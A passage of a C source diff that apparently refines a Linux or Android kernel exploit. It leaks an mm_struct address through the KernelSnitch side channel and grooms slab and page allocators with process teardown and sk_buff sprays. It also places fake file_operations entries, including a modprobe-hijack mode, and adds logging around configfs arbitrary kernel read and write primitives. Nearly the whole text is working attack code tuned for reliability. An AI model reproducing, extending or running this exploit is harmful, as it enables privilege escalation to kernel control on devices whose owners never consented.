       slide_bank_targets[0] = data_addr(ASHMEM_MISC_FOPS);
+#endif
     }
 #else
     slide_bank_parents[0] = fake_fops;
@@ -1891,9 +2650,23 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
                                slide_bank_targets[slot]);
         }
       } else {
+#if defined(APP_MODPROBE_HIJACK) && APP_MODPROBE_HIJACK
+        if (rmg_modprobe_mode) {
+          for (size_t slot = 0; slot < 4; slot++) {
+            put_slide_bank_entry(p, payload_base, slot,
+                                 slide_bank_parents[slot],
+                                 slide_bank_targets[slot]);
+          }
+        } else {
+          put_slide_bank_entry(p, payload_base, 0,
+                               slide_bank_parents[0],
+                               slide_bank_targets[0]);
+        }
+#else
         put_slide_bank_entry(p, payload_base, 0,
                              slide_bank_parents[0],
                              slide_bank_targets[0]);
+#endif
       }
 #else
       put_slide_bank_entry(p, payload_base, 0,
@@ -2041,9 +2814,7 @@ static void cleanup_failed_kernel_page(const char *reason) {
   pr_info("kernel page cleanup failure=%s stage=kernelsnitch done\n", reason);
   pr_info("kernel page cleanup failure=%s stage=prepare-children begin count=%zu\n",
           reason, prepare_ctx.mm_cnt);
-  for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
-    kill_child(prepare_ctx.childs[i]);
-  }
+  reap_all_prepare_ctx();
   pr_info("kernel page cleanup failure=%s stage=prepare-children done\n", reason);
   cleanup_page_prepare_state();
 }
@@ -2054,7 +2825,7 @@ uintptr_t prepare_kernel_page(int payload_mode) {
     APP_CONTROLLED_MM_GROUP_RECLAIM
   return prepare_controlled_kernel_page(payload_mode);
 #else
-  close_reclaim_sockets();
+  retire_reclaim_sockets();
 #if defined(APP_REQUIRE_FRESH_P0_SESSION) && APP_REQUIRE_FRESH_P0_SESSION
   cleanup_page_prepare_state();
 #endif
@@ -2083,6 +2854,7 @@ uintptr_t prepare_kernel_page(int payload_mode) {
 #endif
 
   int cpu_count = (int)sysconf(_SC_NPROCESSORS_ONLN);
+  uintptr_t configured_end = KERNELSNITCH_IDENTITY_END;
 #if defined(APP_REQUIRE_FRESH_P0_SESSION) && APP_REQUIRE_FRESH_P0_SESSION
   ks = kernelsnitch_setup(
       MM_STRUCT_SZ, MM_ORDER, cpu_count, KSNITCH_COLLISIONS,
@@ -2096,11 +2868,34 @@ uintptr_t prepare_kernel_page(int payload_mode) {
     search_min_object_index = APP_SLIDE_MIN_OBJECT_INDEX;
     search_max_object_index = APP_SLIDE_MAX_OBJECT_INDEX;
   }
-  kernelsnitch_set_search_bounds(
-      ks, KERNELSNITCH_IDENTITY_START,
-      APP_KERNEL_PAGE_KSNITCH_IDENTITY_END,
-      search_min_object_index, search_max_object_index,
-      APP_KERNEL_PAGE_KSNITCH_EXACT_PARTITION);
+  {
+    uintptr_t win_start = KERNELSNITCH_IDENTITY_START;
+    uintptr_t win_end = APP_KERNEL_PAGE_KSNITCH_IDENTITY_END;
+    uintptr_t hint = ks_mm_window_hint ? ks_mm_window_hint : ks_mm_hint_load();
+    if (hint) {
+      /* Recentre on the known-good mm slab page. */
+      win_start = (hint - (1ULL << 30)) & ~((1ULL << 30) - 1);
+      win_end = win_start + (4ULL << 30);
+      if (win_start < KERNELSNITCH_IDENTITY_START) {
+        win_start = KERNELSNITCH_IDENTITY_START;
+      }
+      if (win_end > KERNELSNITCH_IDENTITY_END) {
+        win_end = KERNELSNITCH_IDENTITY_END;
+      }
+      if (win_end - win_start < (1ULL << 30) &&
+          win_start + (1ULL << 30) <= KERNELSNITCH_IDENTITY_END) {
+        win_end = win_start + (1ULL << 30);
+      }
+    }
+    pr_info("dbg page window hint=%016zx src=%s win=%016zx-%016zx pid=%d\n",
+            hint, ks_mm_window_hint ? "global" : (hint ? "file" : "none"),
+            (uintptr_t)win_start, (uintptr_t)win_end, (int)getpid());
+    kernelsnitch_set_search_bounds(
+        ks, win_start, win_end,
+        search_min_object_index, search_max_object_index,
+        APP_KERNEL_PAGE_KSNITCH_EXACT_PARTITION);
+    configured_end = win_end;
+  }
 #endif
   configure_kernelsnitch_profile(ks, payload_mode);
 #else
@@ -2158,14 +2953,15 @@ uintptr_t prepare_kernel_page(int payload_mode) {
 
   if (!kernelsnitch_found_collisions(ks)) {
     pr_warning("KernelSnitch collision finding failed\n");
+    /* Stale slab hint must not pin the next prepare onto a region that no
+     * longer holds free mm_struct; fall back to a wide clean search. */
+    ks_mm_hint_clear();
 #if defined(APP_PHYS_VIRTUAL_BASE_ORACLE) && APP_PHYS_VIRTUAL_BASE_ORACLE
     cleanup_failed_kernel_page("collision");
 #else
     kernelsnitch_cleanup(ks);
     ks = NULL;
-    for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
-      kill_child(prepare_ctx.childs[i]);
-    }
+    reap_all_prepare_ctx();
     cleanup_page_prepare_state();
 #endif
     return 0;
@@ -2174,15 +2970,21 @@ uintptr_t prepare_kernel_page(int payload_mode) {
   kernelsnitch_bruteforce(ks);
   uintptr_t leaked = ks->mm_struct;
   if (leaked == (uintptr_t)-1) {
-    pr_warning("KernelSnitch mm_struct leak failed\n");
+    uintptr_t h = ks_mm_window_hint ? ks_mm_window_hint : ks_mm_hint_load();
+    pr_warning("KernelSnitch mm_struct leak failed hint=%016zx hint_pfn=%lx "
+               "src=%s end_bound=%016zx end_pfn=%lx slabs=%zu candidates=%zu "
+               "hits=%zu\n",
+               h, direct_pfn(h),
+               ks_mm_window_hint ? "global" : (h ? "file" : "none"),
+               configured_end, direct_pfn(configured_end),
+               ks->diag_slabs, ks->diag_candidates, ks->diag_hits);
+    ks_mm_hint_clear();
 #if defined(APP_PHYS_VIRTUAL_BASE_ORACLE) && APP_PHYS_VIRTUAL_BASE_ORACLE
     cleanup_failed_kernel_page("mm-leak");
 #else
     kernelsnitch_cleanup(ks);
     ks = NULL;
-    for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
-      kill_child(prepare_ctx.childs[i]);
-    }
+    reap_all_prepare_ctx();
     cleanup_page_prepare_state();
 #endif
     return 0;
@@ -2195,19 +2997,29 @@ uintptr_t prepare_kernel_page(int payload_mode) {
   uintptr_t base = leaked & ~(ORDER3_SIZE - 1);
 #if defined(APP_REQUIRE_FRESH_P0_SESSION) && APP_REQUIRE_FRESH_P0_SESSION
   size_t object_index = (leaked - base) / MM_STRUCT_SZ;
-  pr_info("mm leaked=%016zx base=%016zx object_index=%zu\n",
-          leaked, base, object_index);
+  uintptr_t h = ks_mm_window_hint ? ks_mm_window_hint : ks_mm_hint_load();
+  pr_info("mm leaked=%016zx base=%016zx object_index=%zu base_pfn=%lx "
+          "hint_pfn=%lx match=%d\n",
+          leaked, base, object_index, direct_pfn(base), direct_pfn(h),
+          h ? (direct_pfn(base) == direct_pfn(h)) : -1);
+#if defined(APP_KERNEL_PAGE_KSNITCH_IDENTITY_END) && \
+    defined(APP_KERNEL_PAGE_KSNITCH_EXACT_PARTITION)
+  if (!ks_mm_window_hint) {
+    ks_mm_window_hint = base;
+    ks_mm_hint_save(base);
+    pr_info("mm window hint=%016zx\n", ks_mm_window_hint);
+  }
+#endif
 #if defined(APP_PAYLOAD) && APP_PAYLOAD && \
     defined(APP_RECLAIM_MAX_DIRECT_BASE)
-  if (base >= APP_RECLAIM_MAX_DIRECT_BASE) {
+  if (!ks_mm_window_hint && !ks_mm_hint_load() &&
+      base >= APP_RECLAIM_MAX_DIRECT_BASE) {
     pr_warning("mm reclaim candidate rejected mode=%d base=%016zx max=%016llx\n",
                payload_mode, base,
                (unsigned long long)APP_RECLAIM_MAX_DIRECT_BASE);
     kernelsnitch_cleanup(ks);
     ks = NULL;
-    for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
-      kill_child(prepare_ctx.childs[i]);
-    }
+    reap_all_prepare_ctx();
     cleanup_page_prepare_state();
     return 0;
   }
@@ -2220,9 +3032,7 @@ uintptr_t prepare_kernel_page(int payload_mode) {
                object_index, APP_SLIDE_MIN_OBJECT_INDEX);
     kernelsnitch_cleanup(ks);
     ks = NULL;
-    for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
-      kill_child(prepare_ctx.childs[i]);
-    }
+    reap_all_prepare_ctx();
     cleanup_page_prepare_state();
     return 0;
   }
@@ -2235,9 +3045,7 @@ uintptr_t prepare_kernel_page(int payload_mode) {
                object_index, APP_SLIDE_MAX_OBJECT_INDEX);
     kernelsnitch_cleanup(ks);
     ks = NULL;
-    for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
-      kill_child(prepare_ctx.childs[i]);
-    }
+    reap_all_prepare_ctx();
     cleanup_page_prepare_state();
     return 0;
   }
@@ -2250,9 +3058,7 @@ uintptr_t prepare_kernel_page(int payload_mode) {
                object_index, APP_FOPS_MIN_OBJECT_INDEX);
     kernelsnitch_cleanup(ks);
     ks = NULL;
-    for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
-      kill_child(prepare_ctx.childs[i]);
-    }
+    reap_all_prepare_ctx();
     cleanup_page_prepare_state();
     return 0;
   }
@@ -2273,9 +3079,7 @@ uintptr_t prepare_kernel_page(int payload_mode) {
 #else
     kernelsnitch_cleanup(ks);
     ks = NULL;
-    for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
-      kill_child(prepare_ctx.childs[i]);
-    }
+    reap_all_prepare_ctx();
     cleanup_page_prepare_state();
 #endif
     return 0;
@@ -2311,6 +3115,18 @@ uintptr_t prepare_kernel_page(int payload_mode) {
   int reclaim_flags = fcntl(reclaim_sv[0], F_GETFL, 0);
   if (reclaim_flags >= 0) {
     fcntl(reclaim_sv[0], F_SETFL, reclaim_flags | O_NONBLOCK);
+  }
+  extra_reclaim_count = 0;
+  for (size_t pair = 0; pair + 1 < SKB_RECLAIM_SOCKET_PAIRS; pair++) {
+    SYSCHK(socketpair(AF_UNIX, SOCK_STREAM, 0, extra_reclaim_sv[pair]));
+    setsockopt(extra_reclaim_sv[pair][0], SOL_SOCKET, SO_SNDBUF,
+               &sndbuf, sizeof(sndbuf));
+    int extra_flags = fcntl(extra_reclaim_sv[pair][0], F_GETFL, 0);
+    if (extra_flags >= 0) {
+      fcntl(extra_reclaim_sv[pair][0], F_SETFL,
+            extra_flags | O_NONBLOCK);
+    }
+    extra_reclaim_count++;
   }
   int pcp_shaping_sv[2];
   SYSCHK(socketpair(AF_UNIX, SOCK_STREAM, 0, pcp_shaping_sv));
@@ -2400,11 +3216,13 @@ uintptr_t prepare_kernel_page(int payload_mode) {
 #if defined(APP_CLOSED_SLABINFO_TOUCH) && APP_CLOSED_SLABINFO_TOUCH
   touch_mm_slabinfo();
 #endif
-  SYSCHK(close(memfd_leak));
-  memfd_leak = -1;
-#if defined(APP_CLOSED_SLABINFO_TOUCH) && APP_CLOSED_SLABINFO_TOUCH
-  touch_mm_slabinfo();
-#endif
+  /* retry18: free the target mm before the late drain triggers so their
+   * slab-drain frees flush the CPU partial list (including the target page)
+   * back to buddy before the skb spray. */
+  if (memfd_leak >= 0) {
+    SYSCHK(close(memfd_leak));
+    memfd_leak = -1;
+  }
   size_t prepare_slabs = prepare_ctx.mm_cnt / mm_objs_per_slab;
   size_t drain_start = early_drain_triggers;
   size_t drain_triggers = prepare_slabs - drain_start;
@@ -2465,21 +3283,57 @@ uintptr_t prepare_kernel_page(int payload_mode) {
   pr_info("mm late cpu-partial drain triggers=%zu\n", drain_triggers);
 #endif
 #endif
+#if 0
+  /* The empty mm_struct slab can sit on SLUB's per-CPU partial list instead of
+   * returning to the buddy allocator, where the sk_buff order-3 fragments can
+   * never reach it.  Killing a contiguous batch of the still-alive prepare
+   * children frees full mm_struct slabs and forces the CPU partial list to
+   * flush; empty slabs (including the leaked one) are then discarded back to
+   * buddy immediately before the sends. */
+  {
+    size_t flush_children = 8 * mm_objs_per_slab;
+    if (flush_children > prepare_ctx.mm_cnt) {
+      flush_children = prepare_ctx.mm_cnt;
+    }
+    for (size_t i = 0; i < flush_children; i++) {
+      if (prepare_ctx.memfds[i] >= 0) {
+        close(prepare_ctx.memfds[i]);
+        prepare_ctx.memfds[i] = -1;
+      }
+      if (prepare_ctx.childs[i] > 0) {
+        kill_child(prepare_ctx.childs[i]);
+        prepare_ctx.childs[i] = -1;
+      }
+    }
+  }
+#if defined(APP_CLOSED_SLABINFO_TOUCH) && APP_CLOSED_SLABINFO_TOUCH
+  touch_mm_slabinfo();
+#endif
+#endif
   int reclaim_sends = SKB_RECLAIM_SENDS;
+#if defined(APP_PAYLOAD) && APP_PAYLOAD
+  if (payload_mode == PAGE_PAYLOAD_SLIDE) {
+    reclaim_sends = APP_SLIDE_RECLAIM_SENDS;
+  }
+#endif
   int reclaim_sent = 0;
 #if defined(APP_REQUIRE_FRESH_P0_SESSION) && APP_REQUIRE_FRESH_P0_SESSION
   int reclaim_errno = 0;
 #endif
-  for (int i = 0; i < reclaim_sends; i++) {
-    errno = 0;
-    ssize_t sent = sendmsg(reclaim_sv[0], &msg, MSG_DONTWAIT);
-    if (sent <= 0) {
+  size_t reclaim_pairs = 1 + extra_reclaim_count;
+  for (size_t pair = 0; pair < reclaim_pairs; pair++) {
+    int sender = pair == 0 ? reclaim_sv[0] : extra_reclaim_sv[pair - 1][0];
+    for (int i = 0; i < reclaim_sends; i++) {
+      errno = 0;
+      ssize_t sent = sendmsg(sender, &msg, MSG_DONTWAIT);
+      if (sent <= 0) {
 #if defined(APP_REQUIRE_FRESH_P0_SESSION) && APP_REQUIRE_FRESH_P0_SESSION
-      reclaim_errno = errno;
+        reclaim_errno = errno;
 #endif
-      break;
+        break;
+      }
+      reclaim_sent++;
     }
-    reclaim_sent++;
   }
 #if defined(APP_CLOSED_SLABINFO_TOUCH) && APP_CLOSED_SLABINFO_TOUCH
   touch_mm_slabinfo();
@@ -2495,8 +3349,9 @@ uintptr_t prepare_kernel_page(int payload_mode) {
           deferred_reap_count);
 #endif
   pr_info("mm late cpu-partial drain triggers=%zu\n", drain_triggers);
-  pr_info("sk_buff reclaim sends=%d/%d mode=%d stop_errno=%d\n",
-          reclaim_sent, reclaim_sends, payload_mode, reclaim_errno);
+  pr_info("sk_buff reclaim sends=%d/%d pairs=%zu mode=%d stop_errno=%d\n",
+          reclaim_sent, reclaim_sends * (int)reclaim_pairs, reclaim_pairs,
+          payload_mode, reclaim_errno);
   log_mm_slabinfo("after-exact-drain-reclaim");
 #else
   pr_info("sk_buff reclaim sends=%d/%d mode=%d\n",
@@ -2626,6 +3481,12 @@ ssize_t configfs_write_once(int fd, uintptr_t target, const void *data, size_t l
 
   errno = 0;
   ssize_t wr = pwrite(fd, data, len, pos);
+  int pw_errno = errno;
+  if (wr != (ssize_t)len) {
+    pr_warning("cfg write short wr=%zd want=%zu pw_errno=%d base=%016zx "
+               "pos=%016zx target=%016zx\n",
+               wr, len, pw_errno, base, (uintptr_t)pos, target);
+  }
   return wr;
 }
 
@@ -2682,6 +3543,12 @@ ssize_t configfs_read_once(int fd, uintptr_t target, void *data, size_t len) {
 
   errno = 0;
   ssize_t rd = pread(fd, data, len, pos);
+  int pread_errno = errno;
+  if (rd != (ssize_t)len) {
+    pr_warning("cfg read short rd=%zd want=%zu pread_errno=%d page=%016zx "
+               "pos=%016zx target=%016zx\n",
+               rd, len, pread_errno, page, (uintptr_t)pos, target);
+  }
   return rd;
 }
 
